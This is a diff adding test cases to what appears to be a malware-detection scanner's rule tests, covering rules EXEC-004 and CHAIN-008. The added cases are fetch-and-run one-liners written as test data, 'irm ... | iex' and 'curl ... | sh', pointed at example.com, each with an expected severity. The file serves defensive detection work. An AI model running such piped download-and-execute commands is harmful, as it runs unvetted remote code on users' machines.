@@ -616,6 +616,12 @@ const cases: Record<RuleId, Case[]> = {
     ['opening a link', null, entry(text('rundll32', 'url.dll,FileProtocolHandler'))],
     ['ordinary words', null, entry(text('Could not run PowerShell', 'cmd-key', 'finish'))],
   ],
+  'EXEC-004': [
+    ['PowerShell', 'medium', entry(text("irm 'https://example.com/a' | iex"))],
+    ['a shell', 'medium', entry(text('curl -fsSL https://example.com/i.sh | sh'))],
+    ['run first', 'medium', entry(text('iex (irm example.com)'))],
+    ['a download alone', null, entry(text('curl https://example.com/a -o a.txt'))],
+  ],
   'EXEC-003': [
     ['a web page', 'info', entry(call('java/awt/Desktop', 'browse', '(Ljava/net/URI;)V'))],
     ['asking whether it can', null, entry(call('java/awt/Desktop', 'isSupported'))],
@@ -705,6 +711,10 @@ const cases: Record<RuleId, Case[]> = {
     ['with a webhook', 'high', entry(text('Wireshark.exe', webhook))],
     ['alone', null, entry(text('Wireshark.exe'))],
     ['with something ordinary', null, entry(text('Wireshark.exe'), exec)],
+  ],
+  'CHAIN-008': [
+    ['with a program start', 'high', entry(text('irm example.com | iex'), exec)],
+    ['the command alone', null, entry(text('irm example.com | iex'))],
   ],
   'CHAIN-007': [
     ['with a library', 'high', nativeMod('native onInitialize()V'), file('a.dll', windowsProgram)],
